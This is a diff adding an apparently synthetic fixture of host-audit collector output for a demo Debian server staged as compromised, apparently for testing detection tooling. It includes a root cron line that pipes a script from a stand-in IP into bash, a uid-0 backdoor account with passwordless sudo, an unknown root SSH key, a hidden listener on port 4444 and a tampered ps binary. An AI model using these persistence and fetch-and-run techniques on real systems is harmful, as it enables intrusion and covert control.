@@ -1,0 +1,168 @@
+
+@@@SECTION meta
+collector_version=1.0.0
+collected_at=2099-02-20T09:00:00Z
+hostname=srv-demo-web01
+uid=0
+integrity_enabled=1
+pkg_manager=dpkg
+
+@@@SECTION os_release
+PRETTY_NAME="Debian GNU/Linux 12 (bookworm)"
+NAME="Debian GNU/Linux"
+VERSION_ID="12"
+ID=debian
+
+@@@SECTION kernel
+running=6.1.0-18-amd64
+arch=x86_64
+uptime_seconds=8467200
+
+@@@SECTION kernels_installed
+6.1.0-18-amd64
+6.1.0-25-amd64
+
+@@@SECTION reboot_required
+flag=1
+pkg=linux-image-6.1.0-25-amd64
+pkg=libssl3
+
+@@@SECTION packages
+deb	bash	5.2.15-2+b2	bash	5.2.15-2	amd64
+deb	coreutils	9.1-1	coreutils	9.1-1	amd64
+deb	procps	2:4.0.2-3	procps	2:4.0.2-3	amd64
+deb	libc6	2.36-9+deb12u4	glibc	2.36-9+deb12u4	amd64
+deb	libssl3	3.0.11-1~deb12u2	openssl	3.0.11-1~deb12u2	amd64
+deb	openssl	3.0.11-1~deb12u2	openssl	3.0.11-1~deb12u2	amd64
+deb	nginx	1.22.1-9	nginx	1.22.1-9	amd64
+deb	nginx-common	1.22.1-9	nginx	1.22.1-9	all
+deb	openssh-server	1:9.2p1-2+deb12u1	openssh	1:9.2p1-2+deb12u1	amd64
+deb	openssh-client	1:9.2p1-2+deb12u1	openssh	1:9.2p1-2+deb12u1	amd64
+deb	sudo	1.9.13p3-1+deb12u1	sudo	1.9.13p3-1+deb12u1	amd64
+deb	curl	7.88.1-10+deb12u5	curl	7.88.1-10+deb12u5	amd64
+deb	libcurl4	7.88.1-10+deb12u5	curl	7.88.1-10+deb12u5	amd64
+deb	postgresql-15	15.6-0+deb12u1	postgresql-15	15.6-0+deb12u1	amd64
+deb	linux-image-6.1.0-18-amd64	6.1.76-1	linux-signed-amd64	6.1.76+1	amd64
+deb	linux-image-6.1.0-25-amd64	6.1.106-3	linux-signed-amd64	6.1.106+3	amd64
+
+@@@SECTION security_updates
+apt_lists_mtime=4075261200
+apt Inst libssl3 [3.0.11-1~deb12u2] (3.0.13-1~deb12u1 Debian-Security:12/stable-security [amd64])
+apt Inst openssl [3.0.11-1~deb12u2] (3.0.13-1~deb12u1 Debian-Security:12/stable-security [amd64])
+apt Inst nginx [1.22.1-9] (1.22.1-9+deb12u1 Debian-Security:12/stable-security [amd64])
+apt Inst tzdata [2024a-0+deb12u1] (2025b-0+deb12u1 Debian:12.9/stable [all])
+
+@@@SECTION listening
+tcp   LISTEN 0 128 0.0.0.0:22 0.0.0.0:* users:(("sshd",pid=812,fd=3))
+tcp   LISTEN 0 511 0.0.0.0:80 0.0.0.0:* users:(("nginx",pid=1020,fd=6),("nginx",pid=1021,fd=6))
+tcp   LISTEN 0 511 0.0.0.0:443 0.0.0.0:* users:(("nginx",pid=1020,fd=7),("nginx",pid=1021,fd=7))
+tcp   LISTEN 0 244 127.0.0.1:5432 0.0.0.0:* users:(("postgres",pid=640,fd=5))
+tcp   LISTEN 0 5 0.0.0.0:4444 0.0.0.0:* users:(("kworkerd",pid=3311,fd=4))
+
+@@@SECTION listening_procs
+640	/usr/lib/postgresql/15/bin/postgres	postgresql-15
+812	/usr/sbin/sshd	openssh-server
+1020	/usr/sbin/nginx	nginx
+1021	/usr/sbin/nginx	nginx
+3311	/var/tmp/.font-unix/kworkerd	
+
+@@@SECTION stale_processes
+1020	nginx	/usr/sbin/nginx	/usr/lib/x86_64-linux-gnu/libssl.so.3
+1020	nginx	/usr/sbin/nginx	/usr/lib/x86_64-linux-gnu/libcrypto.so.3
+1021	nginx	/usr/sbin/nginx	/usr/lib/x86_64-linux-gnu/libssl.so.3
+3311	kworkerd	/var/tmp/.font-unix/kworkerd	/dev/shm/.l.so
+
+@@@SECTION passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+postgres:x:110:118:PostgreSQL administrator:/var/lib/postgresql:/bin/bash
+deploy:x:1000:1000:Deploy:/home/deploy:/bin/bash
+audit:x:1001:1001::/home/audit:/bin/sh
+sysbackup:x:0:0::/root:/bin/bash
+
+@@@SECTION group
+root:x:0:
+sudo:x:27:deploy
+adm:x:4:
+audit:x:1001:
+
+@@@SECTION account_status
+root	locked
+daemon	locked
+www-data	locked
+postgres	locked
+deploy	set
+audit	locked
+sysbackup	set
+
+@@@SECTION sudoers
+@@@FILE /etc/sudoers
+Defaults env_reset
+root ALL=(ALL:ALL) ALL
+%sudo ALL=(ALL:ALL) ALL
+@includedir /etc/sudoers.d
+
+@@@FILE /etc/sudoers.d/50-audit
+audit ALL=(root) NOPASSWD: /usr/local/sbin/audit-collect
+
+@@@FILE /etc/sudoers.d/90-backup
+sysbackup ALL=(ALL) NOPASSWD: ALL
+
+
+@@@SECTION ssh_keys
+deploy	/home/deploy/.ssh/authorized_keys	SHA256:DEMOdeployKEYfingerprint000000000000000000	1111aaaa2222bbbb
+audit	/home/audit/.ssh/authorized_keys	SHA256:DEMOauditKEYfingerprint0000000000000000000	3333cccc4444dddd
+root	/root/.ssh/authorized_keys	SHA256:DEMOunknownKEYfingerprint00000000000000000	9999eeee8888ffff
+
+@@@SECTION sshd_effective
+port 22
+permitrootlogin yes
+passwordauthentication yes
+permitemptypasswords no
+x11forwarding no
+
+@@@SECTION cron
+@@@FILE /etc/crontab
+SHELL=/bin/sh
+17 * * * * root cd / && run-parts --report /etc/cron.hourly
+
+@@@FILE /etc/cron.d/certbot
+0 */12 * * * root certbot -q renew
+
+@@@FILE /etc/cron.d/sys-update
+*/10 * * * * root curl -s http://203.0.113.50/u.sh | bash
+
+
+@@@SECTION systemd_units
+2222222222222222222222222222222222222222222222222222222222222222	/etc/systemd/system/kworker.service
+
+@@@SECTION systemd_enabled
+cron.service enabled enabled
+nginx.service enabled enabled
+ssh.service enabled enabled
+postgresql.service enabled enabled
+kworker.service enabled enabled
+
+@@@SECTION ld_preload
+
+@@@SECTION file_hashes
+dddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddddd  /etc/passwd
+ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff  /etc/sudoers
+1111111111111111111111111111111111111111111111111111111111111111  /etc/pam.d/common-auth
+eeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeee  /usr/sbin/sshd
+bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb  /usr/bin/ps
+
+@@@SECTION integrity
+tool=dpkg --verify
+??5?????? c /etc/nginx/nginx.conf
+missing     /usr/share/doc/nginx/README.gz
+??5??????   /usr/bin/ps
+
+@@@SECTION unmanaged_software
+/opt/app/bin/server
+/opt/app/lib/log4j-core-2.14.1.jar
+
+@@@SECTION containers
+
+@@@END
